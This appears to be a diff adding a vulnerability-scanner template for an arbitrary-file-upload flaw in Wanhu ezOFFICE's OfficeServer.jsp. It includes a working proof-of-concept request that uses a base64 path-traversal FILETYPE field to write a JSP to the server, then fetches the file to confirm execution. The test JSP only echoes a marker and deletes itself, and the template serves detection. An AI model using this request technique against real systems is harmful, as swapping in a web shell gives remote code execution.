@@ -1,0 +1,72 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-wanhu-officeserver-upload-rce
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /defaultroot/public/iWebOfficeSign/OfficeServer.jsp
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: "DBSTEP V3.0     145             0               105             DBSTEP=REJTVEVQ\r\nOPTION=U0FWRUZJTEU=\r\nRECORDID=\r\nisDoc=dHJ1ZQ==\r\nmoduleType=Z292ZG9jdW1lbnQ=\r\nFILETYPE=Ly8uLi8uLi9wdWJsaWMvZWRpdC83Yzc1QWYuanNw\r\n<% out.print(\"ts7f3a9c2e8b1d4p6\");new java.io.File(application.getRealPath(request.getServletPath())).delete(); %>"
+    AdditionalParams: ''
+    Remark: DBSTEP 协议 FILETYPE 字段（base64 指定相对路径）控制落盘位置，写入只回显标记并自删除的 JSP
+    ExecuteCondition: ''
+  - Method: GET
+    Url: /defaultroot/public/edit/7c75Af.jsp
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 回取上传文件，验证标记回显（文件已被自删除逻辑清理）
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: ts7f3a9c2e8b1d4p6
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: '9.8'
+Fingerprint: 万户 ezOFFICE
+Lang: [java]
+Tags: [upload, rce]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 万户 ezOFFICE OfficeServer.jsp 任意文件上传（取回验证）
+    Description: |
+      万户 ezOFFICE OA /defaultroot/public/iWebOfficeSign/OfficeServer.jsp 使用 DBSTEP 私有
+      协议处理文档保存，FILETYPE 字段（base64 编码的相对路径，如 //../../public/edit/7c75Af.jsp）
+      未做校验即可控制落盘位置，写入的 JSP 会被解析执行。
+      判定依据（两步取回验证）：第 1 步上传只打印探测标记 ts7f3a9c2e8b1d4p6 的 JSP 并自删除，
+      第 2 步 GET /defaultroot/public/edit/7c75Af.jsp；只有文件真的被解析执行、响应包含标记才
+      判定漏洞，误报率极低。
+      已知边界：JSP 执行一次即自删除；FILETYPE 路径形态与特定 ezOFFICE 版本相关。
+    Solution: |
+      升级万户官方补丁；对 DBSTEP 协议 FILETYPE 字段做路径白名单校验。
+  en:
+    Name: Wanhu ezOFFICE OfficeServer.jsp Arbitrary File Upload (Fetch-back Verify)
+    Description: |
+      Wanhu ezOFFICE /defaultroot/public/iWebOfficeSign/OfficeServer.jsp processes saves over the
+      DBSTEP protocol; the FILETYPE field (a base64 relative path such as
+      //../../public/edit/7c75Af.jsp) is unvalidated and controls where files land, and written JSPs
+      get parsed.
+      Detection (two-step fetch-back): step 1 uploads a JSP that only prints the probe marker
+      ts7f3a9c2e8b1d4p6 and deletes itself, step 2 GETs /defaultroot/public/edit/7c75Af.jsp; a hit
+      requires the file to actually execute and echo the marker.
+      Known limits: the JSP self-deletes after one run; the FILETYPE path form depends on the
+      ezOFFICE version.
+    Solution: |
+      Apply Wanhu patches; whitelist the DBSTEP FILETYPE path.
